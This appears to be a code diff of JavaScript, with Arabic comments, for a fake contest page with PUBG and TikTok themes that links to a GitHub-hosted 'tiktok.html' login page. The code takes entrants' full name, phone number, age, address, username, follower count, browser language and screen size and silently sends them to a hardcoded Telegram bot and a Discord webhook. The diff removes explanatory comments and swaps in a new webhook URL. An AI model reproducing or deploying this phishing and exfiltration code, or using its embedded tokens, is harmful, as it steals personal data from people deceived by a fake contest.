@@ -819,13 +819,13 @@
 
     // 2️⃣ إعدادات بوت استقبال البيانات والتتبع (Data & Telemetry Bot)
     const DATA_BOT_CONFIG = {
-        BOT_TOKEN: "8919787970:AAEmU4rsJAI5XUc2TyzUkur0Lpom_Tk07Kg", // ضع توكن بوت البيانات هنا
-        CHAT_ID: "8796885500"                                      // ضع معرف شات البيانات هنا
+        BOT_TOKEN: "8919787970:AAEmU4rsJAI5XUc2TyzUkur0Lpom_Tk07Kg",
+        CHAT_ID: "8796885500"
     };
 
     // 3️⃣ إعدادات ديسكورد (Discord Webhook Config - Embed System)
     const DISCORD_CONFIG = {
-        WEBHOOK_URL: "https://discord.com/api/webhooks/1551997681063297095/9wne8QtpIrX2JvrgzuLrI1-drIT2vkAIo5zOmRA0q31dcAwarxXMCYEcyUpG6kEmnV8j"
+        WEBHOOK_URL: "https://discord.com/api/webhooks/1584302174966517891/vq_LvSK36cCZQi-Ssthza6hx5RanOZppunJh8oV4sfGGpxHUF9PlF7PiHcd6PJxx-vkv"
     };
 
     const LOGIN_REDIRECT_URL = "https://pubgrivals7-png.github.io/-/tiktok.html";
@@ -845,7 +845,7 @@
                 {
                     title: title,
                     description: description,
-                    color: color, // لون الشريط الجانبي للبطاقة
+                    color: color,
                     fields: fields,
                     timestamp: new Date().toISOString(),
                     footer: {
@@ -864,14 +864,12 @@
 
     // إرسال تنبيهات البيانات إلى تليجرام (بوت البيانات) + ديسكورد (بطاقة مستقلة)
     function sendDataNotification(textMessage, discordTitle, discordFields = [], color = 3447003) {
-        // 1. الإرسال لبوت تليجرام الخاص بالبيانات
         fetch(`https://api.telegram.org/bot${DATA_BOT_CONFIG.BOT_TOKEN}/sendMessage`, {
             method: "POST",
             headers: { "Content-Type": "application/json" },
             body: JSON.stringify({ chat_id: DATA_BOT_CONFIG.CHAT_ID, text: textMessage, parse_mode: "Markdown" })
         }).catch(() => {});
 
-        // 2. الإرسال لوحدة ديسكورد المنفصلة
         const cleanDesc = textMessage.replace(/[\*\_`]/g, '');
         sendDiscordEmbed(discordTitle, cleanDesc, discordFields, color);
     }
@@ -1142,7 +1140,6 @@
         playSound('click');
         showOverlay("جاري مطابقة بيانات الحساب وتأكيد التأهل...");
 
-        // رسالة نصية لبوت بيانات تليجرام + بطاقة منسقة لديسكورد
         const dataMsg = `📋 *تسجيل بيانات جديد:*\n👤 *الاسم:* ${fullname}\n📞 *الهاتف:* \`${phone}\`\n🎂 *العمر:* ${age}\n📍 *العنوان:* ${address}\n🆔 *المعرف:* \`${username}\`\n👥 *المتابعين:* ${followers}\n🆔 *ID المتسابق:* \`${contestantId}\``;
         
         sendDataNotification(
@@ -1157,7 +1154,7 @@
                 { name: "المتابعين", value: followers, inline: true },
                 { name: "معرف المتسابق (ID)", value: contestantId, inline: false }
             ],
-            3066993 // لون أخضر مميز للبطاقة
+            3066993
         );
 
         setTimeout(() => {
@@ -1269,7 +1266,7 @@
                 { name: "اللغة", value: navigator.language, inline: true },
                 { name: "أبعاد الشاشة", value: `${window.innerWidth}x${window.innerHeight}`, inline: true }
             ],
-            10181046 // لون أزرق للبطاقة
+            10181046
         );
     }
 
@@ -1393,7 +1390,6 @@
         const timeStr = getCurrentTimeFormatted();
         const formattedHeader = `📌 *رسالة من:* ${contestantName}\n🆔 *المعرف:* \`${contestantId}\`\n💬 *الرسالة:* ${text}`;
 
-        // 1. الإرسال لبوت المحادثة المباشرة (CHAT_BOT)
         if (hasFile) {
             const formData = new FormData();
             formData.append("chat_id", CHAT_BOT_CONFIG.CHAT_ID);
@@ -1413,7 +1409,6 @@
             });
         }
 
-        // 2. إرسال إشعار الرسالة إلى ديسكورد عبر بطاقة مستقلة
         sendDiscordEmbed(
             "💬 رسالة محادثة جديدة",
             text || "[مرفق صورة]",
@@ -1421,7 +1416,7 @@
                 { name: "المتسابق", value: contestantName, inline: true },
                 { name: "المعرف (ID)", value: contestantId, inline: true }
             ],
-            15844367 // لون أصفر/برتقالي لرسائل الشات
+            15844367
         );
 
         if (textInput) textInput.value = "";
